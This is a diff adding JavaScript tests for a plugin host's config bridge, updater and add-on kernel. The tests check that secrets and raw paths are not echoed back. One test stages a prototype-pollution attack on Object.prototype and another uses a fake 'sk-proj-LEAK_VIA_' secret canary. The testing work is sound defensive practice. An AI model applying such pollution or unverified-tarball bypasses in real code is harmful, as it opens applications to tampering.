+    readCurrentPolicy: () => ({
+      schemaVersion: 1,
+      approved: {
+        'cfg-test-addon': { pluginId: 'cfg-test-addon', version: '1.0.0', rendererSha256: plugSha, mainHookBundleSha256: null },
+      },
+    }),
+  });
+
+  const postBridge = (port, token, route, bodyObj) =>
+    new Promise((resolve, reject) => {
+      const payload = JSON.stringify(bodyObj);
+      const req = http.request(
+        {
+          hostname: '127.0.0.1',
+          port,
+          path: route,
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json',
+            'Content-Length': Buffer.byteLength(payload),
+            Origin: 'https://remote.example',
+            Authorization: `Bearer ${token}`,
+          },
+        },
+        (res) => {
+          let raw = '';
+          res.on('data', (c) => {
+            raw += c;
+          });
+          res.on('end', () => resolve(JSON.parse(raw)));
+        }
+      );
+      req.on('error', reject);
+      req.end(payload);
+    });
+
+  let conflictSrv = null;
+  try {
+    const startRes = await bridgeSrv.configure({ enabled: true, bindHost: '127.0.0.1', port: 0 });
+    assert.equal(startRes.ok, true);
+    const boundPort = startRes.status.listeningPort;
+    const bridgeTok = startRes.status.token;
+
+    const readPluginFiles = await postBridge(boundPort, bridgeTok, '/v1/config/read', {
+      pluginId: 'cfg-test-addon',
+      scopeId: 'test:plugin-files',
+    });
+    assert.equal(readPluginFiles.rawText, null);
+    assert.equal(Array.isArray(readPluginFiles.items), true);
+    assert.equal(readPluginFiles.items.length, 1);
+    assert.equal(readPluginFiles.items[0].status, 'error');
+    assert.equal(readPluginFiles.items[0].rawText, null, 'plugin-files corrupt item rawText must be stripped');
+    assert.equal(readPluginFiles.items[0].reason, 'ERR_CONFIG_CORRUPT_DESKTOP_RECOVERY_REQUIRED');
+    assert.equal(readPluginFiles.items[0].diagnostic.code, 'ERR_CONFIG_CORRUPT_DESKTOP_RECOVERY_REQUIRED');
+    assert.equal(JSON.stringify(readPluginFiles).includes('sk-proj-LEAK_VIA_'), false);
+
+    const writeCasRes = await postBridge(boundPort, bridgeTok, '/v1/config/write', {
+      pluginId: 'cfg-test-addon',
+      scopeId: 'test:file-scope',
+      rawJson: '{}',
+      expectedSha256: 'wrong-sha',
+    });
+    assert.equal(writeCasRes.ok, false);
+    assert.equal(writeCasRes.reason, 'ERR_CONFIG_CAS_CONFLICT');
+    assert.equal(writeCasRes.snapshot.rawText, null, '/v1/config/write CAS conflict must strip corrupt snapshot.rawText');
+    assert.equal(writeCasRes.snapshot.reason, 'ERR_CONFIG_CORRUPT_DESKTOP_RECOVERY_REQUIRED');
+    assert.equal(JSON.stringify(writeCasRes).includes('sk-proj-LEAK_VIA_'), false);
+
+    const restoreCasRes = await postBridge(boundPort, bridgeTok, '/v1/config/restore', {
+      pluginId: 'cfg-test-addon',
+      scopeId: 'test:file-scope',
+      backupFileName: 'mcp.json.20261208.bak',
+      expectedSha256: 'wrong-sha',
+    });
+    assert.equal(restoreCasRes.ok, false);
+    assert.equal(restoreCasRes.reason, 'ERR_CONFIG_CAS_CONFLICT');
+    assert.equal(restoreCasRes.snapshot.rawText, null, '/v1/config/restore CAS conflict must strip corrupt snapshot.rawText');
+    assert.equal(restoreCasRes.snapshot.reason, 'ERR_CONFIG_CORRUPT_DESKTOP_RECOVERY_REQUIRED');
+    assert.equal(JSON.stringify(restoreCasRes).includes('sk-proj-LEAK_VIA_'), false);
+
+    // EADDRINUSE Zero-Raw-Echo on remote-bridge-server start()
+    conflictSrv = createRemoteBridgeServer({
+      configPath: path.join(rbTmp, 'remote-bridge-clash.json'),
+      allowedOrigins: ['https://remote.example'],
+    });
+    const clashRes = await conflictSrv.configure({ enabled: true, bindHost: '127.0.0.1', port: boundPort });
+    assert.equal(clashRes.ok, false);
+    assert.equal(clashRes.reason, 'ERR_REMOTE_BRIDGE_LISTEN_FAILED');
+    assert.equal(clashRes.diagnostic.code, 'ERR_REMOTE_BRIDGE_LISTEN_FAILED');
+  } finally {
+    if (conflictSrv) await conflictSrv.stop();
+    await bridgeSrv.stop();
+    rmSafe(rbTmp);
+  }
+
+  // 7. Remaining Zero-Raw-Echo sites: host-self-updater, trust-verifier, trusted-asset-verifier
+  const badPolicyCheck = await checkHostUpdate({
+    currentHostVersion: '4.1.0',
+    trustedSourcesPolicy: {
+      get hostSource() {
+        throw new Error('raw internal path C:\\Users\\secret\\file.json');
+      },
+    },
+  });
+  assert.equal(badPolicyCheck.ok, false);
+  assert.equal(badPolicyCheck.reason, 'ERR_TRUSTED_SOURCES_CORRUPTED');
+  assert.equal(badPolicyCheck.diagnostic.code, 'ERR_TRUSTED_SOURCES_CORRUPTED');
+
+  const badSavePolicy = saveTrustedSourcesPolicyAtomic(path.join(os.tmpdir(), 'unused.json'), {
+    get hostSource() {
+      throw new Error('raw policy getter error');
+    },
+  });
+  assert.equal(badSavePolicy.ok, false);
+  assert.equal(badSavePolicy.reason, 'ERR_TRUSTED_SOURCES_CORRUPTED');
+  assert.equal(badSavePolicy.diagnostic.code, 'ERR_TRUSTED_SOURCES_CORRUPTED');
+
+  const updHostTmp = makeTempDir('extenra-v410-upd-');
+  try {
+    fs.writeFileSync(path.join(updHostTmp, 'addon-host-loader.js'), '// host loader stub\n', 'utf8');
+    const badArchiveApply = await applyHostUpdate({
+      currentHostVersion: '4.1.0',
+      hostDataDir: updHostTmp,
+      trustedSourcesPolicy: { hostSource: { owner: 'jaeseongs95', repo: 'extenra' }, trustedOwners: ['jaeseongs95'] },
+      fetchJson: async () => ({
+        ok: true,
+        data: {
+          tag_name: 'v4.2.0',
+          draft: false,
+          prerelease: false,
+          html_url: 'https://github.com/jaeseongs95/extenra/releases/tag/v4.2.0',
+          assets: [],
+        },
+      }),
+      fetchBuffer: async () => ({ ok: true, buffer: Buffer.from('not-a-valid-gzip') }),
+      allowUnverifiedTarball: true,
+    });
+    assert.equal(badArchiveApply.ok, false);
+    assert.equal(badArchiveApply.reason, 'ERR_ARCHIVE_EXTRACT_FAILED');
+    assert.equal(badArchiveApply.diagnostic.code, 'ERR_ARCHIVE_EXTRACT_FAILED');
+  } finally {
+    rmSafe(updHostTmp);
+  }
+
+  const badSnapHook = loadVerifiedMainHookModule(
+    'main.js',
+    path.join(os.tmpdir(), 'definitely-missing-bundle-dir-v410'),
+    { pluginId: 'missing-plug', trustLevel: 'trusted' },
+    null,
+    { strictTrustPolicy: false }
+  );
+  assert.equal(badSnapHook.ok, false);
+  assert.equal(badSnapHook.reason, 'ERR_BUNDLE_ROOT_NOT_FOUND');
+  assert.equal(badSnapHook.diagnostic.code, 'ERR_BUNDLE_ROOT_NOT_FOUND');
+
+  // 8. context-v3 direct openHostBridgeDialog fallback & kernel Object.prototype.diagnostic immunity
+  const minDoc = {
+    documentElement: { setAttribute() {}, removeAttribute() {}, appendChild() {}, querySelectorAll: () => [] },
+    head: { appendChild() {}, querySelectorAll: () => [] },
+    body: { appendChild() {}, querySelectorAll: () => [] },
+    createElement: () => ({ setAttribute() {}, style: {}, appendChild() {}, remove() {}, addEventListener() {}, removeEventListener() {} }),
+    addEventListener() {},
+    removeEventListener() {},
+    querySelector: () => null,
+    querySelectorAll: () => [],
+  };
+  const minWin = {
+    document: minDoc,
+    addEventListener() {},
+    removeEventListener() {},
+    matchMedia: () => ({ matches: false, addEventListener() {}, removeEventListener() {} }),
+    navigator: { language: 'en-US' },
+  };
+  const directCtx = createAddonContextV3({
+    doc: minDoc,
+    win: minWin,
+    pluginMeta: { pluginId: 'ctx-direct', version: '1.0.0', trustLevel: 'restricted', apiVersion: 3 },
+    hostVersion: '4.1.0',
+    surface: 'desktop',
+    storageV3: { createPluginStorage: () => Object.freeze({}) },
+    themeAndI18n: {
+      createThemeHandle: () => Object.freeze({}),
+      createI18nHandle: () => Object.freeze({}),
+    },
+    assertActive: () => {},
+    addDisposer: () => {},
+    reportError: () => {},
+  });
+  const directDlg = directCtx.ui.openHostBridgeDialog();
+  assert.equal(directDlg.ok, false);
+  assert.equal(directDlg.reason, 'ERR_HOST_BRIDGE_DIALOG_UNAVAILABLE');
+  assert.equal(Object.isFrozen(directDlg), true);
+  assert.equal(Object.isFrozen(directDlg.diagnostic), true);
+
+  Object.defineProperty(Object.prototype, 'diagnostic', {
+    configurable: true,
+    get() {
+      return { code: 'POISONED' };
+    },
+    set() {
+      throw new Error('POISONED_DIAGNOSTIC_SETTER');
+    },
+  });
+  try {
+    const k = createRendererKernel({ doc: minDoc, win: minWin });
+    const tok = 'tok-proto-diag';
+    k.boot({
+      hostBridge: {
+        docGenId: 1,
+        profileId: 'test',
+        setPortalClaim: () => ({ ok: true }),
+        saveSettings: async () => ({ ok: true }),
+        reportError: () => {},
+        ping: () => ({ ok: true }),
+        readConfigScope: async () => ({ ok: false, reason: 'ERR_CONFIG_READ_FAILED' }),
+      },
+      docGenId: 1,
+      hostToken: tok,
+      surface: 'desktop',
+    });
+    const hCtx = k.createPluginHandle(
+      {
+        pluginId: 'proto-diag-plug',
+        version: '1.0.0',
+        apiVersion: 3,
+        trustLevel: 'trusted',
+        hasConfigBridge: true,
+        configScopes: [{ scopeId: 's1', access: 'ro', maxBytes: 4096 }],
+      },
+      tok
+    );
+    const readRes = await hCtx.configBridge.read('s1');
+    assert.equal(readRes.ok, false);
+    assert.equal(readRes.diagnostic.code, 'ERR_CONFIG_READ_FAILED');
+    k.disposePlugin('proto-diag-plug', tok);
+  } finally {
+    delete Object.prototype.diagnostic;
+  }
 });
